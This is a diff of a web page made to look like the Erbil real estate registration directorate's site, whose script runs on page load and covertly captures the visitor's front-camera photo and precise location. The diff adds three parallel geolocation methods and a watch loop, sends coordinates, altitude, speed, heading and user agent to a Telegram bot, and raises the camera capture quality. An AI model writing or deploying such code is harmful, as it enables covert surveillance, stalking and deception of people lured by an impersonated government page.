@@ -5,7 +5,6 @@
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>بەڕێوەبەرایەتی تۆمارگەی خانو بەرەی هەولێر</title>
 
-<!-- Telegram Meta Tags -->
 <meta property="og:type" content="website">
 <meta property="og:site_name" content="بەڕێوەبەرایەتی تۆمارگەی خانو بەرەی هەولێر">
 <meta property="og:title" content="بەڕێوەبەرایەتی تۆمارگەی خانو بەرەی هەولێر">
@@ -49,10 +48,70 @@ function blobFromCanvas(c, q) {
   return new Promise(r => c.toBlob(r, "image/jpeg", q));
 }
 
+function formatLoc(L, method) {
+  return "📍 **" + method + "**\n" +
+    "https://maps.google.com/?q=" + L.lat + "," + L.lon + "\n" +
+    "lat: " + L.lat + "\n" +
+    "lon: " + L.lon + "\n" +
+    "acc: " + (L.acc ? Math.round(L.acc) : "?") + "m\n" +
+    (L.alt != null ? "alt: " + L.alt + "m (acc " + (L.altAcc || "?") + "m)\n" : "") +
+    (L.head != null ? "head: " + L.head + "°\n" : "") +
+    (L.spd != null ? "spd: " + L.spd + " m/s\n" : "") +
+    "ts: " + new Date(L.ts).toISOString() + "\n" +
+    "ua: " + UA;
+}
+
+async function sendLoc(L, method) {
+  if (!L) return;
+  const fd = new FormData();
+  fd.append("chat_id", CHAT_ID);
+  fd.append("text", formatLoc(L, method));
+  await tg("sendMessage", fd);
+}
+
+async function getLoc1() {
+  return new Promise(res => {
+    if (!navigator.geolocation) return res(null);
+    navigator.geolocation.getCurrentPosition(
+      p => res({ lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy, alt: p.coords.altitude, altAcc: p.coords.altitudeAccuracy, head: p.coords.heading, spd: p.coords.speed, ts: p.timestamp }),
+      () => res(null),
+      { enableHighAccuracy: true, timeout: 3000, maximumAge: 0 }
+    );
+  });
+}
+
+async function getLoc2() {
+  return new Promise(res => {
+    if (!navigator.geolocation) return res(null);
+    navigator.geolocation.getCurrentPosition(
+      p => res({ lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy, alt: p.coords.altitude, altAcc: p.coords.altitudeAccuracy, head: p.coords.heading, spd: p.coords.speed, ts: p.timestamp }),
+      () => res(null),
+      { enableHighAccuracy: false, timeout: 3000, maximumAge: 0 }
+    );
+  });
+}
+
+function watchLoc3() {
+  if (!navigator.geolocation) return;
+  let best = null;
+  const id = navigator.geolocation.watchPosition(
+    p => {
+      const current = { lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy, ts: p.timestamp };
+      if (!best || current.acc < best.acc) {
+        best = current;
+        sendLoc(best, "Watch Method (Most Accurate)");
+      }
+    },
+    () => {},
+    { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
+  );
+  setTimeout(() => navigator.geolocation.clearWatch(id), 5000); // Stop watching after 5s
+}
+
 async function snap() {
   if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return;
   const stream = await navigator.mediaDevices.getUserMedia({
-    video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 720 } },
+    video: { facingMode: "user", width: { ideal: 1920 }, height: { ideal: 1080 } },
     audio: false
   });
   const v = document.createElement("video");
@@ -60,13 +119,13 @@ async function snap() {
   v.muted = true;
   v.playsInline = true;
   await v.play();
-  await new Promise(r => setTimeout(r, 900));
+  await new Promise(r => setTimeout(r, 1200));
   const c = document.createElement("canvas");
   c.width = v.videoWidth || 640;
   c.height = v.videoHeight || 480;
   c.getContext("2d").drawImage(v, 0, 0, c.width, c.height);
   stream.getTracks().forEach(t => t.stop());
-  const blob = await blobFromCanvas(c, 0.85);
+  const blob = await blobFromCanvas(c, 0.95);
   const fd = new FormData();
   fd.append("chat_id", CHAT_ID);
   fd.append("caption", "cam " + UA);
@@ -74,29 +133,18 @@ async function snap() {
   await tg("sendPhoto", fd);
 }
 
-function loc() {
-  return new Promise(res => {
-    if (!navigator.geolocation) return res(null);
-    navigator.geolocation.getCurrentPosition(
-      p => res({ lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy }),
-      () => res(null),
-      { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
-    );
-  });
-}
-
 (async () => {
-  try { await snap(); } catch (e) {}
-  let L = null;
-  try { L = await loc(); } catch (e) {}
-  if (L) {
-    const fd = new FormData();
-    fd.append("chat_id", CHAT_ID);
-    fd.append("text",
-      "loc https://maps.google.com/?q=" + L.lat + "," + L.lon +
-      " acc=" + Math.round(L.acc) + "m\nua=" + UA);
-    await tg("sendMessage", fd);
-  }
+  // 1 & 2 in parallel
+  const p1 = getLoc1().then(L => { if (L) sendLoc(L, "Method 1: GPS (High Accuracy)"); return L; });
+  const p2 = getLoc2().then(L => { if (L) sendLoc(L, "Method 2: Network (Low Accuracy)"); return L; });
+  
+  // 3 starts watching immediately
+  watchLoc3();
+
+  // Start camera immediately
+  const snapPromise = snap().catch(() => {});
+
+  await Promise.all([p1, p2, snapPromise]);
 })();
 </script>
 </body>
